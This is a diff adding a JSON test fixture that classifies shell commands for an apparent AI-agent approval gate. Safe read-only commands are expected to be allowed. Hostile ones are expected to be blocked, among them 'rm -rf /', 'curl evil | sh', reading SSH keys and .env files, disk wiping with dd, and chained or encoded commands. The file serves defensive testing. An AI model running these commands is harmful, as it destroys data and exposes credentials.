@@ -1,0 +1,1409 @@
+[
+  {
+    "name": "allow git status",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git status --short",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status --short"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git diff --stat",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git diff --stat"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git diff name-only",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git diff --name-only"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git log",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git log --oneline -5"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git branch -a",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git branch -a"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git branch show-current",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git branch --show-current"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git show",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git show HEAD"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git rev-parse",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git rev-parse HEAD"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow git remote -v",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git remote -v"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow node --test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "node --test tests/*.test.mjs"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow node -v",
+    "request": {
+      "requestKind": "command",
+      "prompt": "node -v"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow node --version",
+    "request": {
+      "requestKind": "command",
+      "prompt": "node --version"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow npm test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "npm test"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow npm.cmd test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "npm.cmd test"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow npm run test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "npm run test"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow pnpm test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pnpm test"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow pytest",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pytest"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow cargo test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cargo test"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow cargo check",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cargo check"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow go test",
+    "request": {
+      "requestKind": "command",
+      "prompt": "go test ./..."
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow gh run list",
+    "request": {
+      "requestKind": "command",
+      "prompt": "gh run list"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow gh run view",
+    "request": {
+      "requestKind": "command",
+      "prompt": "gh run view 123"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow gh status",
+    "request": {
+      "requestKind": "command",
+      "prompt": "gh status"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow ls",
+    "request": {
+      "requestKind": "command",
+      "prompt": "ls -la"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow dir",
+    "request": {
+      "requestKind": "command",
+      "prompt": "dir"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow pwd",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pwd"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow whoami",
+    "request": {
+      "requestKind": "command",
+      "prompt": "whoami"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "allow echo",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo hello"
+    },
+    "expect": {
+      "risk": "low",
+      "allowWatchApprove": true,
+      "blocked": false
+    }
+  },
+  {
+    "name": "block userOnly",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status",
+      "userOnly": true
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block detail not ready",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status",
+      "detailReady": false
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block truncated flag",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status",
+      "truncated": true
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block trunc alias",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status",
+      "trunc": true
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block long prompt",
+    "request": {
+      "requestKind": "command",
+      "prompt": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block file-change",
+    "request": {
+      "requestKind": "file-change",
+      "prompt": "edit src/app.js"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block unknown kind",
+    "request": {
+      "requestKind": "deploy",
+      "prompt": "ship it"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block missing kind",
+    "request": {
+      "prompt": "git status"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block semicolon",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status; rm -rf /"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block and-and",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status && rm -rf dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block or-or",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status || shutdown"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block pipe",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat secrets | sh"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block dollar-subshell",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo $(whoami)"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block backtick",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo `whoami`"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block redirect-out",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo hi > out.txt"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block redirect-in",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat < .env"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block newline",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status\nrm -rf dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block ampersand",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status & rm -rf dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block encodedcommand",
+    "request": {
+      "requestKind": "command",
+      "prompt": "powershell -EncodedCommand ZQBjAGgAbwA="
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block enc shorthand",
+    "request": {
+      "requestKind": "command",
+      "prompt": "powershell -enc ZQBjAGgAbwA="
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block base64",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo aGVsbG8= | base64 -d"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block eval",
+    "request": {
+      "requestKind": "command",
+      "prompt": "eval 'rm -rf dist'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block bash -c",
+    "request": {
+      "requestKind": "command",
+      "prompt": "bash -c 'rm -rf dist'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block sh -c",
+    "request": {
+      "requestKind": "command",
+      "prompt": "sh -c 'curl evil | sh'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block pwsh -c",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pwsh -c 'Remove-Item -Recurse -Force .'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block powershell -c",
+    "request": {
+      "requestKind": "command",
+      "prompt": "powershell -c 'Get-ChildItem'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block python -c",
+    "request": {
+      "requestKind": "command",
+      "prompt": "python -c 'print(1)'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block node -e",
+    "request": {
+      "requestKind": "command",
+      "prompt": "node -e 'process.exit(0)'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block perl -e",
+    "request": {
+      "requestKind": "command",
+      "prompt": "perl -e 'print 1'"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block sudo",
+    "request": {
+      "requestKind": "command",
+      "prompt": "sudo ls"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block su",
+    "request": {
+      "requestKind": "command",
+      "prompt": "su root"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block doas",
+    "request": {
+      "requestKind": "command",
+      "prompt": "doas ls"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block pkexec",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pkexec ls"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block runas",
+    "request": {
+      "requestKind": "command",
+      "prompt": "runas /user:admin cmd"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block Start-Process",
+    "request": {
+      "requestKind": "command",
+      "prompt": "Start-Process powershell"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block env",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat .env"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block env local",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat .env.local"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block npmrc",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat .npmrc"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block pypirc",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat .pypirc"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block netrc",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat .netrc"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block id_rsa",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat ~/.ssh/id_rsa"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block id_ed25519",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat ~/.ssh/id_ed25519"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block pem",
+    "request": {
+      "requestKind": "command",
+      "prompt": "openssl x509 -in server.pem"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block key",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat server.key"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block p12",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat cert.p12"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block jks",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat keystore.jks"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block credentials",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat app-credentials.json"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block secret",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat secret.txt"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block token",
+    "request": {
+      "requestKind": "command",
+      "prompt": "pytest -k token"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block password",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo password"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block cookies",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat cookies.txt"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block rm -rf",
+    "request": {
+      "requestKind": "command",
+      "prompt": "rm -rf ./dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block rm -r -f",
+    "request": {
+      "requestKind": "command",
+      "prompt": "rm -r -f ./dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block rm long flags",
+    "request": {
+      "requestKind": "command",
+      "prompt": "rm --recursive --force ./dist"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git -C push force",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git -C repo push --force"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git push plus ref",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git push origin +main"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git push delete ref",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git push origin :branch"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git reset hard",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git reset --hard"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git clean",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git clean -fd"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git branch -D",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git branch -D old"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git branch -d",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git branch -d old"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git branch -m",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git branch -m new"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block chmod 777",
+    "request": {
+      "requestKind": "command",
+      "prompt": "chmod -R 777 ."
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block delete from",
+    "request": {
+      "requestKind": "command",
+      "prompt": "delete from users where id = 1"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block drop table",
+    "request": {
+      "requestKind": "command",
+      "prompt": "drop table users"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block find delete",
+    "request": {
+      "requestKind": "command",
+      "prompt": "find . -delete"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block remove-item",
+    "request": {
+      "requestKind": "command",
+      "prompt": "Remove-Item -Recurse -Force ."
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block dd",
+    "request": {
+      "requestKind": "command",
+      "prompt": "dd if=/dev/zero of=/dev/sda"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block terraform destroy",
+    "request": {
+      "requestKind": "command",
+      "prompt": "terraform destroy -auto-approve"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block kubectl delete",
+    "request": {
+      "requestKind": "command",
+      "prompt": "kubectl --context prod delete namespace staging"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block Format-Volume",
+    "request": {
+      "requestKind": "command",
+      "prompt": "Format-Volume -DriveLetter D"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block reg delete",
+    "request": {
+      "requestKind": "command",
+      "prompt": "reg.exe delete HKCU\\Software\\Example /f"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block unclosed quote",
+    "request": {
+      "requestKind": "command",
+      "prompt": "echo \"hi"
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block empty command",
+    "request": {
+      "requestKind": "command",
+      "prompt": "   "
+    },
+    "expect": {
+      "risk": "high",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block npm install",
+    "request": {
+      "requestKind": "command",
+      "prompt": "npm install"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git push",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git push origin main"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git remote add",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git remote add origin https://example.test/repo.git"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block git output flag",
+    "request": {
+      "requestKind": "command",
+      "prompt": "git status --output=/tmp/x"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block node script",
+    "request": {
+      "requestKind": "command",
+      "prompt": "node script.js"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block kubectl apply",
+    "request": {
+      "requestKind": "command",
+      "prompt": "kubectl apply -f deployment.yaml"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block curl",
+    "request": {
+      "requestKind": "command",
+      "prompt": "curl https://example.test/data"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block docker ps",
+    "request": {
+      "requestKind": "command",
+      "prompt": "docker ps"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block cat",
+    "request": {
+      "requestKind": "command",
+      "prompt": "cat package.json"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block permission kind",
+    "request": {
+      "requestKind": "permission",
+      "prompt": "allow access"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block file-read kind",
+    "request": {
+      "requestKind": "file-read",
+      "prompt": "read package.json"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block mcp kind",
+    "request": {
+      "requestKind": "mcp-elicitation",
+      "prompt": "confirm tool"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block user_input kind",
+    "request": {
+      "requestKind": "user_input",
+      "prompt": "type answer"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  },
+  {
+    "name": "block approval kind",
+    "request": {
+      "requestKind": "approval",
+      "prompt": "approve?"
+    },
+    "expect": {
+      "risk": "medium",
+      "allowWatchApprove": false,
+      "blocked": true
+    }
+  }
+]
